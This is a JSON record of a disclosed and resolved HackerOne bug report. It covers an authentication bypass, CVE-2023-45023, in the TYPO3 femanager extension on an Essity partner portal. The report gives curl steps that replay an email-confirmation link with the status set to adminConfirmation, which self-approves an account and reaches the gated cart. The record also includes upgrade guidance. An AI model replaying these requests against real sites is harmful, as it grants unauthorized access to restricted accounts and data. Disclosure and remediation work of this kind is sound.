@@ -1,0 +1,116 @@
+{
+  "id": 3986567,
+  "global_id": "Z2lkOi8vaGFja2Vyb25lL1JlcG9ydC8zOTg2NTY3",
+  "url": "https://hackerone.com/reports/3986567",
+  "title": "Authentication Bypass via CVE-2023-45023 in TYPO3 femanager on ████████",
+  "state": "Closed",
+  "substate": "resolved",
+  "severity_rating": "medium",
+  "readable_substate": "Resolved",
+  "created_at": "2026-09-01T11:29:58.945Z",
+  "submitted_at": "2026-09-01T11:29:59.184Z",
+  "is_member_of_team?": false,
+  "is_organization_group_member?": false,
+  "is_triager?": false,
+  "reporter": {
+    "disabled": false,
+    "username": "tenzai",
+    "url": "/tenzai",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/89xpegdo7qbb8360zurqalxjx5w4/324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c"
+    },
+    "is_me?": false,
+    "cleared": true,
+    "verified": true,
+    "hackerone_triager": false,
+    "hacker_mediation": false
+  },
+  "team": {
+    "id": 109248,
+    "url": "https://hackerone.com/essity",
+    "handle": "essity",
+    "profile_picture_urls": {
+      "small": "https://profile-photos.hackerone-user-content.com/variants/wds9tsdw2rclypa3m596vwa57zq0/324c26e3e97dbf1b7fba89a867e5c1f98baf7f31597ec50d1667c465821fad8c",
+      "medium": "https://profile-photos.hackerone-user-content.com/variants/wds9tsdw2rclypa3m596vwa57zq0/38973c35242c194573a0be49a81d17c030b6e6db028bdb8c8ac1a88c9451beca"
+    },
+    "permissions": [],
+    "submission_state": "open",
+    "default_currency": "usd",
+    "awards_miles": false,
+    "offers_bounties": false,
+    "state": "public_mode",
+    "only_cleared_hackers": false,
+    "pentest_feature_enabled?": false,
+    "pentest_retesting_ends_at": null,
+    "profile": {
+      "name": "Essity",
+      "twitter_handle": "",
+      "website": "http://essity.com",
+      "about": ""
+    }
+  },
+  "has_bounty?": false,
+  "can_view_team": true,
+  "can_view_report": true,
+  "is_external_bug": false,
+  "is_published": false,
+  "is_participant": false,
+  "has_collaborators": false,
+  "submitted_by_team_member": false,
+  "submitted_with_assistant": true,
+  "stage": 4,
+  "public": true,
+  "visibility": "full",
+  "cve_ids": [
+    "CVE-2023-45023"
+  ],
+  "singular_disclosure_disabled": true,
+  "disclosed_at": "2026-12-03T07:44:44.243Z",
+  "bug_reporter_agreed_on_going_public_at": "2026-12-03T06:14:29.492Z",
+  "team_member_agreed_on_going_public_at": "2026-12-03T07:44:44.045Z",
+  "comments_closed?": false,
+  "facebook_team?": false,
+  "team_private?": false,
+  "vulnerability_information": "## Summary\n\nThe TYPO3 `femanager` extension deployed on `████████` is affected by CVE-2023-45023. The email-confirmation endpoint at `/anmeldung.html` dispatches on an attacker-controllable `tx_femanager_registration[status]` GET parameter with no server-side validation that the `adminConfirmation` transition was actually requested by an administrator. By registering a normal account and then replaying the confirmation link with `status` changed from `userConfirmation` to `adminConfirmation`, an unauthenticated user self-approves their own account (`disable=0`, `txFemanagerConfirmedbyadmin=1`) and gains access to the TopService area, which is otherwise gated behind manual administrator approval for vetted sales partners / healthcare professionals.\n\n## Steps To Reproduce\n\n### Step 1 — Register an account\nSubmit the registration form at `POST /anmeldung.html`. Registration succeeds and a confirmation email is sent:\nResponse: `HTTP 303`, flash message `\"Vielen Dank für Ihre Anfrage. Bitte überprüfen Sie Ihr E-Mail-Konto, um das Profil zu bestätigen.\"` The confirmation email contains a link of the form:\n`/anmeldung.html?tx_femanager_registration[action]=confirmCreateRequest&tx_femanager_registration[controller]=New&tx_femanager_registration[hash]=<HASH>&tx_femanager_registration[status]=userConfirmation&tx_femanager_registration[user]=<UID>&cHash=<CHASH>`\n\n### Step 2 — Confirm the email normally (status=userConfirmation)\n```bash\nHASH=\"<hash-from-email>\"\nUID=\"<uid-from-email>\"\nCHASH=\"<chash-from-email>\"\n\ncurl -s -i \"https://████████/anmeldung.html?tx_femanager_registration%5Baction%5D=confirmCreateRequest&tx_femanager_registration%5Bcontroller%5D=New&tx_femanager_registration%5Bhash%5D=$HASH&tx_femanager_registration%5Bstatus%5D=userConfirmation&tx_femanager_registration%5Buser%5D=$UID&cHash=$CHASH\"\n```\nResponse: `HTTP 303`, `Content-Length: 0` — email confirmed (normal flow). The account is now pending administrator approval.\n\n### Step 3 — Bypass admin approval (change status to adminConfirmation)\nReplay the identical link with only `status` changed to `adminConfirmation`:\n```bash\ncurl -s -i \"https://████████/anmeldung.html?tx_femanager_registration%5Baction%5D=confirmCreateRequest&tx_femanager_registration%5Bcontroller%5D=New&tx_femanager_registration%5Bhash%5D=$HASH&tx_femanager_registration%5Bstatus%5D=adminConfirmation&tx_femanager_registration%5Buser%5D=$UID&cHash=$CHASH\"\n```\nResponse: `HTTP 303`, `Content-Length: 0` — accepted with the same success redirect as Step 2. The deployed `NewController::confirmCreateRequestAction()` routes `status=adminConfirmation` straight into `statusAdminConfirmation()`, which sets `setTxFemanagerConfirmedbyadmin(true)` and `setDisable(false)` and persists the user — with no `adminHash` check (the pre-7.2.2 code path fixed by CVE-2023-45023). No administrator action occurred.\n\n### Step 4 — Log in\n```bash\ncurl -s -i 'https://████████/topservice.html' \\\n  -X POST \\\n  --data \"user=$EMAIL\" \\\n  --data 'pass=TenzaiTest123!' \\\n  --data 'logintype=login'\n```\nResponse: `HTTP 200`, a `fe_typo_user` session cookie is set, and the authenticated landing page renders:\n`<h1>Herzlich willkommen im TopService von Essity, der Bilddatenbank für unsere Vertriebspartner!</h1>`\n\n### Step 5 — Access the gated ordering area\n```bash\nSESSION=\"<session-cookie-from-step-4>\"\n\ncurl -s -i 'https://████████/topservice/warenkorb.html' -b \"fe_typo_user=$SESSION\"\n```\nResponse: `HTTP 200`, page title `Warenkorb` (the TopService cart) — the partner-only ordering area is fully accessible.\n\n████████\n\n## Impact\n\nAny anonymous internet user can register and self-activate an account, completely defeating the administrator-approval control that restricts the TopService portal to vetted Essity sales partners and healthcare professionals. This yields unauthorized access to partner-only content (the \"Bilddatenbank\" media catalog) and the ordering/cart functionality. Because approval is the sole gate protecting this area, its bypass is a full access-control failure reachable pre-authentication.\n\n## Remediation\n\nUpgrade `in2code/femanager` to ≥ 7.2.2, which validates a separate admin-only `adminHash` before honouring an `adminConfirmation` transition. Until then, ensure the admin-approval status change cannot be driven by a user-supplied `status` value on the public confirmation endpoint.",
+  "weakness": {
+    "id": 152,
+    "name": "Missing Authorization"
+  },
+  "original_report_id": null,
+  "original_report_url": null,
+  "attachments": [],
+  "allow_singular_disclosure_at": null,
+  "vote_count": 1,
+  "voters": [
+    "2026"
+  ],
+  "severity": {
+    "rating": "medium",
+    "author_type": "Team"
+  },
+  "structured_scope": {
+    "databaseId": 991966,
+    "asset_type": "URL",
+    "asset_identifier": "https://medical.essity.de",
+    "max_severity": "critical"
+  },
+  "abilities": {
+    "assignable_team_members": [],
+    "assignable_team_member_groups": [],
+    "can_view_ave_report?": false
+  },
+  "is_exploit_agent_supported?": false,
+  "is_linear_agent_ui_supported?": false,
+  "summaries": [
+    {
+      "category": "team",
+      "can_view?": true,
+      "can_create?": false
+    },
+    {
+      "category": "researcher",
+      "can_view?": true,
+      "can_create?": false
+    }
+  ]
+}
